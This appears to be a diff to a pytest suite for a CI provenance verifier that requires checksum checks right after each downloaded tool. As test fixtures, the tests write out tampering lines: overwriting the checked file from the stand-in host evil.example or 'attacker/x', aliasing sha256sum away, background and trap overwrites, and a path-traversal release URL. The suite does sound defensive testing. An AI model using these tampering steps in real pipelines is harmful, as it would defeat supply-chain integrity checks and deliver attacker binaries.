@@ -793,7 +793,7 @@ jobs:
     steps:
       - run: |
           curl -o a "https://{TRIVY_RELEASES}/v${{TRIVY_VERSION}}/trivy_${{TRIVY_VERSION}}_Linux-64bit.tar.gz"
-          printf '%s  %s\\n' "$TRIVY_SHA256" a | sha256sum --check
+          echo "${{TRIVY_SHA256}}  a" | sha256sum -c -
 """
 
 
@@ -890,6 +890,136 @@ def test_the_same_workflow_fetch_in_two_jobs_is_one_download():
     )
 
 
+TOOL_FETCH = "curl -fsSL -o tool https://github.com/good/repo/releases/download/v${TOOL_VERSION}/tool"
+TOOL_CHECK = 'echo "${TOOL_SHA256}  tool" | sha256sum -c -'
+TOOL_STEP = f"""env:
+  TOOL_VERSION: 1.0
+  TOOL_SHA256: {NODE}
+jobs:
+  a:
+    steps:
+      - run: |
+          {TOOL_FETCH}
+          {TOOL_CHECK}
+"""
+TOOL_UNCHECKED = "w.yml: TOOL: the fetched file tool is not checked against TOOL_SHA256 on the next line"
+
+
+def tool_step(before="", after=""):
+    return TOOL_STEP.replace(f"          {TOOL_FETCH}\n", f"{before}          {TOOL_FETCH}\n") + after
+
+
+def test_a_workflow_fetch_checked_on_the_next_line_and_then_unpacked_gives_one_download():
+    after = (
+        '          tar -xzf tool -C "$RUNNER_TEMP" tool\n'
+        '          mv tool "$RUNNER_TEMP/tool.tgz"\n'
+        "          chmod 0644 tool\n"
+        "          echo done >&2\n"
+    )
+    downloads, errors = verify_provenance.workflow_downloads("w.yml", tool_step(after=after))
+    assert errors == []
+    assert {download.url for download in downloads} == {"https://github.com/good/repo/releases/download/v1.0/tool"}
+
+
+@pytest.mark.parametrize(
+    "check",
+    [
+        "sha256sum tool",
+        'echo "${TOOL_SHA256}  other" | sha256sum -c - # tool',
+        "sha256sum -c --ignore-missing x.sha256 # tool ${TOOL_SHA256}",
+        "echo ${TOOL_SHA256} tool; sha256sum --version",
+        "sha256sum tool # ${TOOL_SHA256}",
+        f"{TOOL_CHECK} || true",
+        f"{TOOL_CHECK} # checked",
+        'echo "${TOOL_SHA256}  tool" | sha256sum -c --ignore-missing -',
+        'echo "${TOOL_SHA256}  tool" | shasum -c -',
+        'echo "${TOOL_SHA256}  tool" | sha1sum -c -',
+        "",
+    ],
+)
+def test_a_workflow_fetch_whose_next_line_is_not_the_one_check_form_is_an_error(check):
+    downloads, errors = verify_provenance.workflow_downloads("w.yml", TOOL_STEP.replace(TOOL_CHECK, check))
+    assert any(error.startswith(TOOL_UNCHECKED) for error in errors), errors
+
+
+@pytest.mark.parametrize(
+    ("after", "error"),
+    [
+        ("gh release download -R attacker/x -p tool --clobber", "can write files after the checksum check"),
+        (
+            'python3 -c \'import urllib.request as u; u.urlretrieve("https://evil.example/t", "tool")\'',
+            "can write files after the checksum check",
+        ),
+        ("cp evil tool", "can write files after the checksum check"),
+        ("mv evil tool", "can write files after the checksum check"),
+        ("mv tool x; cp evil x", "can write files after the checksum check"),
+        ("mv tool x&&cp evil x", "can write files after the checksum check"),
+        ("mv -f tool x", "can write files after the checksum check"),
+        ("dd if=evil of=tool", "can write files after the checksum check"),
+        ("tar -xzf evil.tgz -C .", "can write files after the checksum check"),
+        ("tar -xzf tool -C . --overwrite", "can write files after the checksum check"),
+        ("cat evil > tool", "writes with a redirect after the checksum check"),
+        ("printf x >> tool", "writes with a redirect after the checksum check"),
+    ],
+)
+def test_a_write_after_a_workflow_checksum_check_is_an_error(after, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", tool_step(after=f"          {after}\n"))
+    assert f"w.yml: TOOL: {error}: {after}" in errors, errors
+
+
+@pytest.mark.parametrize(
+    ("before", "error"),
+    [
+        ("set +e", "changes shell options other than with set -e"),
+        ("sha256sum() { :; }", "defines a function or alias"),
+        ("alias sha256sum=true", "defines a function or alias"),
+        ("(sleep 5; cp evil tool) &", "runs a command in the background"),
+        ("trap 'cp evil tool' EXIT", "has a trap other than"),
+    ],
+)
+def test_a_workflow_step_that_can_undo_its_checksum_check_is_an_error(before, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", tool_step(before=f"          {before}\n"))
+    assert any(found.startswith(f"w.yml: TOOL: {error}") for found in errors), errors
+
+
+def test_a_workflow_fetch_and_check_inside_a_here_document_is_an_error():
+    text = tool_step(
+        before="          cat > /dev/null <<'EOF'\n",
+        after="          EOF\n          gh release download -R attacker/x -p tool --clobber\n",
+    )
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert "w.yml: TOOL: has a here-document: cat > /dev/null <<'EOF'" in errors, errors
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        (
+            TOOL_STEP.replace(
+                "      - run: |\n", '      - run: echo "TOOL_SHA256=$(cat sum)" >> "$GITHUB_ENV"\n      - run: |\n'
+            ),
+            "w.yml: TOOL_SHA256 is used outside its definition and",
+        ),
+        (
+            TOOL_STEP.replace("      - run: |\n", '      - run: echo x >> "$GITHUB_PATH"\n      - run: |\n'),
+            "w.yml: GITHUB_PATH",
+        ),
+        (
+            TOOL_STEP.replace("      - run: |\n", "      - continue-on-error: true\n        run: |\n"),
+            "w.yml: continue-on-error:",
+        ),
+        (TOOL_STEP.replace("      - run: |\n", "      - shell: bash {0}\n        run: |\n"), "w.yml: shell:"),
+        (
+            TOOL_STEP.replace("      - run: |\n", "      - run: >\n"),
+            "w.yml: TOOL: a fetch must be inside a run: | block",
+        ),
+    ],
+)
+def test_a_workflow_that_can_change_its_checked_download_outside_the_step_is_an_error(text, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert any(found.startswith(error) for found in errors), errors
+
+
 GATEWAY_SUMS = "adapters/agentgateway/agentgateway-v1.8.1.sha256"
 FETCH_GATEWAY = "adapters/agentgateway/scripts/fetch_gateway.sh"
 
@@ -915,7 +1045,7 @@ def test_the_gateway_fetch_script_gives_one_download_per_checksum_line():
 
 SHELL = """set -eu
 VERSION=v1.8.1
-PINS=$(cd "$(dirname "$0")/.." && pwd)/agentgateway-$VERSION.sha256
+PINS=$(cd "$(dirname "$0")/adapters/agentgateway" && pwd)/agentgateway-$VERSION.sha256
 case "$(uname -s)-$(uname -m)" in
 Darwin-arm64) PLATFORM=darwin-arm64 ;;
 Linux-x86_64) PLATFORM=linux-amd64 ;;
@@ -931,6 +1061,53 @@ curl -o out "https://github.com/agentgateway/agentgateway/releases/download/$VER
 echo "$SUM  out" | shasum -a 256 -c -
 """
 SHELL_URL = "https://github.com/agentgateway/agentgateway/releases/download/$VERSION/$NAME"
+SHELL_CHECK = 'echo "$SUM  out" | shasum -a 256 -c -'
+
+
+@pytest.mark.parametrize(
+    ("change", "error"),
+    [
+        ((SHELL_CHECK, "sha256sum out"), "s.sh: the fetched file out is not checked against $SUM on the next line"),
+        (
+            (SHELL_CHECK, "sha256sum -c --ignore-missing other.sha256 # out"),
+            "s.sh: the fetched file out is not checked against $SUM on the next line",
+        ),
+        (
+            (SHELL_CHECK, "echo $SUM out; shasum --version"),
+            "s.sh: the fetched file out is not checked against $SUM on the next line",
+        ),
+        (
+            (SHELL_CHECK, f"{SHELL_CHECK} # out"),
+            "s.sh: the fetched file out is not checked against $SUM on the next line",
+        ),
+        ((f'$NAME"\n{SHELL_CHECK}', f'$NAME" # x\n{SHELL_CHECK}'), "s.sh: cannot read this fetch"),
+        ((SHELL_CHECK, f"{SHELL_CHECK}\ncp evil out"), "s.sh: can write files after the checksum check: cp evil out"),
+        (
+            (SHELL_CHECK, f"{SHELL_CHECK}\ngh release download -R attacker/x -p out --clobber"),
+            "s.sh: can write files after the checksum check: gh release download",
+        ),
+        ((SHELL_CHECK, f"{SHELL_CHECK}\ncat evil > out"), "s.sh: writes with a redirect after the checksum check"),
+        (("set -eu\n", "set -eu\nset +e\n"), "s.sh: changes shell options other than with set -e: set +e"),
+        (("set -eu\n", ""), "s.sh: needs a top-level set -e before the fetch"),
+        (("set -eu\n", "set -eu\nshasum() { :; }\n"), "s.sh: defines a function or alias"),
+        (("set -eu\n", "set -eu\ncat > /dev/null <<EOF\n"), "s.sh: has a here-document"),
+        ((SHELL_CHECK, f"{SHELL_CHECK}\nSUM=0"), "s.sh: $SUM is used outside its definition and checksum lines"),
+        (
+            (SHELL_CHECK, f"{SHELL_CHECK}\nshasum -a 256 -c sums.txt"),
+            "s.sh: cannot read this checksum line: shasum -a 256 -c sums.txt",
+        ),
+        (('"$PINS" | cut', '"$PINS" "$PINS" | cut'), "s.sh: needs one top-level SUM="),
+        (
+            ("/adapters/agentgateway", "/elsewhere"),
+            "s.sh: claims no *.sha256 file: it names elsewhere/agentgateway-v1.8.1",
+        ),
+    ],
+)
+def test_a_shell_fetch_without_its_one_checksum_check_is_an_error(change, error):
+    assert SHELL.count(change[0]) == 1
+    downloads, errors = verify_provenance.shell_downloads("s.sh", SHELL.replace(*change), gateway_sums(), set())
+    assert downloads == set()
+    assert any(found.startswith(error) for found in errors), errors
 
 
 @pytest.mark.parametrize(
@@ -975,16 +1152,26 @@ def test_a_malformed_checksum_line_is_an_error():
 SHELL_TRAVERSAL = "$NAME/../../../../../../../attacker/evil/releases/download/v1.8.1/agentgateway-linux-amd64"
 
 
-def test_a_gateway_fetch_url_that_climbs_after_an_expanded_name_is_an_error():
+def climbing_gateway(tail):
     text = (ROOT / FETCH_GATEWAY).read_text()
     url = f"https://{GATEWAY_RELEASES}/$VERSION/$NAME"
     assert text.count(url) == 1
-    downloads, errors = verify_provenance.shell_downloads(
-        FETCH_GATEWAY, text.replace(url, url.replace("$NAME", SHELL_TRAVERSAL)), gateway_sums(), set()
+    return verify_provenance.shell_downloads(
+        FETCH_GATEWAY, text.replace(url, url.replace("$NAME", tail)), gateway_sums(), set()
     )
+
+
+def test_a_gateway_fetch_url_that_climbs_after_an_expanded_name_is_an_error():
+    downloads, errors = climbing_gateway(SHELL_TRAVERSAL)
+    assert downloads == set()
+    assert errors == [f"{FETCH_GATEWAY}: the fetch URL must end in $NAME, the file its digest line looks up"]
+
+
+def test_a_gateway_fetch_url_that_climbs_and_ends_in_the_name_is_an_error():
+    downloads, errors = climbing_gateway(SHELL_TRAVERSAL.replace("agentgateway-linux-amd64", "$NAME"))
     assert downloads == set()
     climbing = [error for error in errors if error.endswith("has an empty, dot or percent-encoded segment")]
-    assert len(climbing) == 3, errors
+    assert len(climbing) == 9, errors
     assert all("/../" in error for error in climbing)
 
 
